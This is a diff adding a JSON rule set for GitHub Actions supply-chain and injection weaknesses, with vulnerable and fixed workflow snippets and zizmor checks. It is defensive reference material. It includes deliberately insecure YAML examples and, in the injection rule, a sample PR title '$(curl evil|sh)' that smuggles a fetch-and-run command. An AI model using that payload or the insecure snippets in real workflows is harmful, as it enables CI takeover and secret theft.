@@ -1,0 +1,95 @@
+{
+  "schemaVersion": "1.1.0",
+  "ecosystem": "GitHub Actions",
+  "language": "github-actions",
+  "rules": [
+    {
+      "id": "gha-unpinned-action",
+      "language": "github-actions",
+      "framework": "GitHub Actions / Supply Chain",
+      "title": "Third-Party Action Pinned to Mutable Tag",
+      "cweId": "CWE-829",
+      "owaspId": "A08:2021",
+      "severity": "HIGH",
+      "relatedPackages": [
+        "actions/checkout",
+        "tj-actions/changed-files"
+      ],
+      "relatedCves": [
+        "CVE-2025-30066"
+      ],
+      "summary": "Tags and branches can be re-pointed by an attacker who compromises the action repo.",
+      "impact": "Secret exfiltration from CI.",
+      "remediationChecklist": [
+        "Pin every action to a full 40-char commit SHA.",
+        "Use Dependabot to bump pins."
+      ],
+      "vulnerableCode": "- uses: tj-actions/changed-files@v35",
+      "remediatedCode": "- uses: tj-actions/changed-files@0123456789abcdef0123456789abcdef01234567 # v46",
+      "securityVerification": {
+        "toolLabel": "pinact / zizmor",
+        "attackerVector": "Retags release to malicious commit.",
+        "safeVerificationTest": "zizmor .github/workflows",
+        "expectedHardenedResult": "No unpinned-uses findings.",
+        "defensePrinciple": "Immutable references only."
+      }
+    },
+    {
+      "id": "gha-pr-target-injection",
+      "language": "github-actions",
+      "framework": "GitHub Actions / Injection",
+      "title": "pull_request_target Checkout of Untrusted Code & Expression Injection",
+      "cweId": "CWE-94",
+      "owaspId": "A03:2021",
+      "severity": "CRITICAL",
+      "relatedPackages": [
+        "actions/checkout"
+      ],
+      "relatedCves": [],
+      "summary": "pull_request_target runs with secrets; checking out PR head or interpolating github.event fields enables injection.",
+      "impact": "Repo takeover and secret theft.",
+      "remediationChecklist": [
+        "Use pull_request for untrusted code.",
+        "Pass untrusted values via env, not ${{ }} in run.",
+        "Set minimal permissions."
+      ],
+      "vulnerableCode": "on: pull_request_target\n- uses: actions/checkout@v4\n  with: { ref: ${{ github.event.pull_request.head.sha }} }\n- run: echo \"${{ github.event.pull_request.title }}\"",
+      "remediatedCode": "on: pull_request\npermissions: { contents: read }\n- run: echo \"$TITLE\"\n  env: { TITLE: ${{ github.event.pull_request.title }} }",
+      "securityVerification": {
+        "toolLabel": "zizmor",
+        "attackerVector": "PR title contains $(curl evil|sh).",
+        "safeVerificationTest": "zizmor .",
+        "expectedHardenedResult": "No template-injection findings.",
+        "defensePrinciple": "Treat event data as untrusted."
+      }
+    },
+    {
+      "id": "gha-excessive-permissions",
+      "language": "github-actions",
+      "framework": "GitHub Actions / Least Privilege",
+      "title": "Workflow Without Restricted GITHUB_TOKEN Permissions",
+      "cweId": "CWE-250",
+      "owaspId": "A05:2021",
+      "severity": "MEDIUM",
+      "relatedPackages": [
+        "actions/checkout"
+      ],
+      "relatedCves": [],
+      "summary": "Default token may be write-all, enlarging compromise impact.",
+      "impact": "Unauthorized repo modification.",
+      "remediationChecklist": [
+        "Add top-level permissions: contents: read.",
+        "Grant write per job only."
+      ],
+      "vulnerableCode": "permissions: write-all",
+      "remediatedCode": "permissions:\n  contents: read",
+      "securityVerification": {
+        "toolLabel": "zizmor",
+        "attackerVector": "Compromised step abuses write token.",
+        "safeVerificationTest": "zizmor .",
+        "expectedHardenedResult": "No excessive-permissions findings.",
+        "defensePrinciple": "Least privilege for tokens."
+      }
+    }
+  ]
+}
